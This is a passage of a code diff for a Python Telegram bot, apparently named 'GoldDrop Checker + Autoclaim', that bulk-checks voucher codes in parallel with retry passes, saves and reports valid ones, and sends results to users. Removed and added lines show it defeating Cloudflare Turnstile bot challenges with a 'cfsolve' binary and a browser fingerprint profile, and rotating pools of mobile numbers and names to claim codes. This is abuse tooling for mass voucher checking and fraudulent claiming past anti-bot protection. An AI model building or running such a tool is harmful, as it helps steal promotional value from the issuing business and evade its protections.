+            f"💾 VALID auto-save → <code>{VALID_FILE}</code>")
 
-        def _retry_new_upi_worker():
+        def bulk_worker():
             try:
-                bot.delete_message(message.chat.id, wait_m.message_id)
-            except Exception:
-                pass
-            _process_claim_with_available_upis(message.chat.id, uid, claim_state)
+                total = len(vouchers)
+                results = []
+                unresolved = []
 
-        orchestrator_pool.submit(_retry_new_upi_worker)
-        return
+                safe_send(m.chat.id, f"▶️ <b>Pass 1/{1+ERROR_RETRY_PASSES}</b> — {total} vouchers")
+                queue = deque(vouchers)
+                in_flight = {}
 
-    codes = extract_codes_flexible(txt)
-    if codes:
-        _enqueue_codes_debounced(message.chat.id, uid, message.from_user.username, codes)
-    else:
-        bot.send_message(message.chat.id, "<b>Check Codes</b> ya <b>Autoclaim</b> chunein.", reply_markup=main_menu_kb(uid))
+                def submit_one():
+                    ok, wait_s = rate_limit_ok(m.from_user.id, RATE_LIMIT_BULK_PER_MIN)
+                    if not ok:
+                        time.sleep(min(wait_s, 3)); return False
+                    try:
+                        v = queue.popleft()
+                    except IndexError:
+                        return False
+                    if not pending_inc(m.from_user.id):
+                        time.sleep(1); return False
+                    f = executor.submit(check_voucher_robust, v, "P1", True)
+                    in_flight[f] = v
+                    return True
 
+                while len(in_flight) < BULK_PARALLEL:
+                    if not submit_one(): break
+
+                completed = 0
+                while in_flight:
+                    done, _ = wait(list(in_flight.keys()), return_when=FIRST_COMPLETED)
+                    for f in done:
+                        v = in_flight.pop(f)
+                        try:
+                            r, info, newly_saved = f.result()
+                        except Exception as e:
+                            r, info, newly_saved = "ERROR", str(e), False
+                        pending_dec(m.from_user.id)
+                        results.append((v, r, info))
+                        completed += 1
+                        if r == "ERROR":
+                            unresolved.append(v)
+                        elif r == "VALID" and newly_saved:
+                            notify_admins_valid(v, info, m.from_user.id)
+                        if completed % 20 == 0:
+                            with valid_file_lock:
+                                sv = len(saved_valid)
+                            safe_send(m.chat.id,
+                                f"⏳ {completed}/{total} | 💾 {sv} VALID | "
+                                f"⚠️ {len(unresolved)} need-retry")
+                        while len(in_flight) < BULK_PARALLEL:
+                            if not submit_one(): break
+
+                for pass_num in range(1, ERROR_RETRY_PASSES + 1):
+                    if not unresolved:
+                        break
+                    to_retry = list(unresolved)
+                    unresolved = []
+                    safe_send(m.chat.id,
+                        f"🔁 <b>Pass {pass_num+1}/{1+ERROR_RETRY_PASSES}</b> — "
+                        f"{len(to_retry)} unresolved vouchers")
+
+                    queue = deque(to_retry)
+                    in_flight = {}
+
+                    while len(in_flight) < BULK_PARALLEL:
+                        if not queue: break
+                        v = queue.popleft()
+                        f = executor.submit(check_voucher_robust, v, f"P{pass_num+1}", True)
+                        in_flight[f] = v
+
+                    retry_done = 0
+                    while in_flight:
+                        done, _ = wait(list(in_flight.keys()), return_when=FIRST_COMPLETED)
+                        for f in done:
+                            v = in_flight.pop(f)
+                            try:
+                                r, info, newly_saved = f.result()
+                            except Exception as e:
+                                r, info, newly_saved = "ERROR", str(e), False
+                            retry_done += 1
+                            results = [(rv, (r if rv == v else rr), (info if rv == v else ri))
+                                       for rv, rr, ri in results]
+                            if r == "ERROR":
+                                unresolved.append(v)
+                            elif r == "VALID" and newly_saved:
+                                notify_admins_valid(v, info, m.from_user.id)
+                            if retry_done % 10 == 0:
+                                safe_send(m.chat.id,
+                                    f"  🔁 Pass {pass_num+1}: {retry_done}/{len(to_retry)} "
+                                    f"| still-unresolved: {len(unresolved)}")
+                            while len(in_flight) < BULK_PARALLEL and queue:
+                                v2 = queue.popleft()
+                                f2 = executor.submit(check_voucher_robust, v2, f"P{pass_num+1}", True)
+                                in_flight[f2] = v2
+
+                valid = sum(1 for _, r, _ in results if r == "VALID")
+                dead  = sum(1 for _, r, _ in results if r == "DEAD")
+                err   = sum(1 for _, r, _ in results if r == "ERROR")
+
+                with valid_file_lock:
+                    saved_total = len(saved_valid)
+
+                if unresolved:
+                    try:
+                        Path(ERRORS_FILE).write_text(
+                            "\n".join(unresolved) + "\n", encoding="utf-8")
+                    except Exception:
+                        pass
+
+                summary = (f"✅ <b>Done!</b> {len(results)} checked\n"
+                           f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                           f"✅ VALID: {valid}\n"
+                           f"🛑 DEAD : {dead}\n"
+                           f"⚠️ ERROR: {err}\n"
+                           f"💾 Total in <code>{VALID_FILE}</code>: {saved_total}")
+                if unresolved:
+                    summary += f"\n📄 {len(unresolved)} still unresolved → {ERRORS_FILE}"
+
+                valid_list = [v for v, r, _ in results if r == "VALID"]
+                if valid_list:
+                    summary += "\n\n🎉 <b>VALID vouchers</b>:\n"
+                    summary += "\n".join(code_block(x) for x in valid_list[:50])
+                    if len(valid_list) > 50:
+                        summary += f"\n... +{len(valid_list)-50} more (use /valid)"
+
+                safe_send(m.chat.id, summary)
+
+                body = "\n".join(f"{v} | {r} | {msg}" for v, r, msg in results)
+                buf = io.BytesIO(body.encode("utf-8"))
+                buf.name = f"golddrop_results_{int(time.time())}.txt"
+                try:
+                    bot.send_document(m.chat.id, buf,
+                                      caption=f"📄 {len(results)} results | ✅ {valid} VALID")
+                except Exception as e:
+                    safe_send(m.chat.id, f"⚠️ Results file fail: {esc(e)}")
+
+            except Exception as e:
+                safe_send(m.chat.id, f"❌ Bulk fail: <code>{esc(e)}</code>")
+
+        threading.Thread(target=bulk_worker, daemon=True).start()
+
+    print("🤖 Bot polling start (FAST & RESILIENT mode)", flush=True)
+    print(f"   Workers={MAX_WORKERS}  CFSOLVE_CONCURRENCY={CFSOLVE_CONCURRENCY}", flush=True)
+    print(f"   Binary={_resolve_cfsolve_bin()}", flush=True)
+    print(f"   Profile={_resolve_profile_path()}", flush=True)
+    print(f"   Mobiles in pool: {len(MOBILES_POOL)}", flush=True)
+    print(f"   Valid file: {os.path.abspath(VALID_FILE)}", flush=True)
+    while True:
+        try:
+            bot.infinity_polling(timeout=25, long_polling_timeout=15, skip_pending=True)
+        except KeyboardInterrupt:
+            print("\n👋 Bot stopped.", flush=True)
+            break
+        except Exception as e:
+            print(f"[polling restart] {e}", flush=True)
+            traceback.print_exc()
+            time.sleep(2)
+
+# ═══════════════════════════════ CLI MODE ═══════════════════════════════
+def run_bulk_file(input_path, output_path=RESULTS_FILE):
+    load_saved_valid()
+    load_progress()
+
+    text = Path(input_path).read_text(encoding="utf-8", errors="ignore")
+    vouchers = collect_vouchers_from_text(text)
+    if not vouchers:
+        print("❌ File me koi voucher nahi mila.", flush=True); return []
+
+    print(f"📄 {len(vouchers)} vouchers — live checking enabled", flush=True)
+    all_results = []
+
+    print(f"\n▶️ PASS 1 — {len(vouchers)} vouchers @ {MAX_WORKERS} workers\n", flush=True)
+    with ThreadPoolExecutor(max_workers=MAX_WORKERS) as ex:
+        futs = {ex.submit(check_voucher_robust, v, "P1", True): v for v in vouchers}
+        done = 0
+        for f in as_completed(futs):
+            v = futs[f]
+            try:
+                r, info, _ = f.result()
+            except Exception as e:
+                r, info = "ERROR", str(e)
+            all_results.append((v, r, info))
+            done += 1
+            if done % 10 == 0:
+                with valid_file_lock:
+                    sv = len(saved_valid)
+                print(f"   progress: {done}/{len(vouchers)} | 💾 {sv} VALID", flush=True)
+
+    unresolved = [v for v, r, _ in all_results if r == "ERROR"]
+    for pass_num in range(1, ERROR_RETRY_PASSES + 1):
+        if not unresolved: break
+        print(f"\n🔁 PASS {pass_num+1} — retrying {len(unresolved)} unresolved\n", flush=True)
+        retry_results = {}
+        with ThreadPoolExecutor(max_workers=MAX_WORKERS) as ex:
+            futs = {ex.submit(check_voucher_robust, v, f"P{pass_num+1}", True): v
+                    for v in unresolved}
+            for f in as_completed(futs):
+                v = futs[f]
+                try:
+                    r, info, _ = f.result()
+                except Exception as e:
+                    r, info = "ERROR", str(e)
+                retry_results[v] = (r, info)
+        all_results = [(v, *retry_results.get(v, (r, i))) if v in retry_results
+                       else (v, r, i) for v, r, i in all_results]
+        unresolved = [v for v, r, _ in all_results if r == "ERROR"]
+
+    order = {v: i for i, v in enumerate(vouchers)}
+    all_results.sort(key=lambda x: order.get(x[0], 10**9))
+
+    with open(output_path, "w", encoding="utf-8") as f:
+        for v, r, m in all_results:
+            f.write(f"{v} | {r} | {m}\n")
+
+    unresolved = [v for v, r, _ in all_results if r == "ERROR"]
+    if unresolved:
+        Path(ERRORS_FILE).write_text("\n".join(unresolved) + "\n", encoding="utf-8")
+
+    valid = sum(1 for _, r, _ in all_results if r == "VALID")
+    dead  = sum(1 for _, r, _ in all_results if r == "DEAD")
+    err   = sum(1 for _, r, _ in all_results if r == "ERROR")
+
+    with valid_file_lock:
+        saved_n = len(saved_valid)
+
+    print(f"\n{'═'*55}", flush=True)
+    print(f"  ✅ VALID   : {valid}", flush=True)
+    print(f"  🛑 DEAD    : {dead}", flush=True)
+    print(f"  ⚠️  ERROR   : {err}", flush=True)
+    print(f"  💾 Saved   : {VALID_FILE} (total {saved_n})", flush=True)
+    if err:
+        print(f"  📄 Unresolved → {ERRORS_FILE}", flush=True)
+    print(f"{'═'*55}\n", flush=True)
+
+    if valid:
+        print("VALID vouchers:", flush=True)
+        for v, r, _ in all_results:
+            if r == "VALID":
+                print(f"  ✅ {v}", flush=True)
+
+    return all_results
 
 def main():
-    resolved = _resolve_cfsolve_bin()
-    if not resolved:
-        print(f"❌ cfsolve not found: {CFSOLVE_BIN}", flush=True)
+    try:
+        mode = sys.argv[1].lower() if len(sys.argv) > 1 else "bot"
+        if mode == "bot":
+            if not _resolve_cfsolve_bin():
+                print(f"❌ cfsolve/challenge binary nahi mila (CFSOLVE_DIR={CFSOLVE_DIR}).", flush=True); sys.exit(1)
+            if not _resolve_profile_path():
+                print(f"❌ profile JSON nahi mila (CFSOLVE_DIR={CFSOLVE_DIR}).", flush=True); sys.exit(1)
+            run_bot()
+        elif mode == "file":
+            if len(sys.argv) < 3:
+                print("❌ Usage: python checker.py file input.txt [output.txt]", flush=True); sys.exit(1)
+            outp = sys.argv[3] if len(sys.argv) > 3 else RESULTS_FILE
+            run_bulk_file(sys.argv[2], outp)
+        else:
+            print("Usage:\n  python checker.py bot\n  python checker.py file input.txt [output.txt]", flush=True)
+    except Exception:
+        traceback.print_exc(file=sys.stdout)
+        sys.stdout.flush()
         sys.exit(1)
-
-    if not os.path.exists(CFSOLVE_FINGERPRINT):
-        print(f"⚠️  Fingerprint missing: {CFSOLVE_FINGERPRINT}", flush=True)
-
-    print("🔎 cfsolve self-test...", flush=True)
-    test_tok = cfsolve_turnstile(CFSOLVE_LOGIN_URL, CFSOLVE_SITEKEY, timeout=25)
-    if not test_tok:
-        print("⚠️ cfsolve self-test did not return a token on startup — bot will still start", flush=True)
-    else:
-        print(f"✅ cfsolve working (token len={len(test_tok)})", flush=True)
-
-    print(f"✅ Binary    : {resolved}", flush=True)
-    print(f"✅ Fingerpr  : {CFSOLVE_FINGERPRINT}", flush=True)
-    print(f"✅ Login URL : {CFSOLVE_LOGIN_URL}", flush=True)
-    print(f"✅ Sitekey   : {CFSOLVE_SITEKEY}", flush=True)
-
-    start_presolve_workers()
-    print(f"[parallel] workers={PARALLEL_COUPONS}", flush=True)
-    print(f"[mobiles] {len(MOBILES_POOL)} mobiles in pool", flush=True)
-    print(f"[names] {len(NAMES_POOL)} names in pool", flush=True)
-    print("GoldDrop Checker + Autoclaim Bot Running (cfsolve presolve queue)...", flush=True)
-    bot.infinity_polling(skip_pending=True, timeout=30)
-
 
 if __name__ == "__main__":
     main()
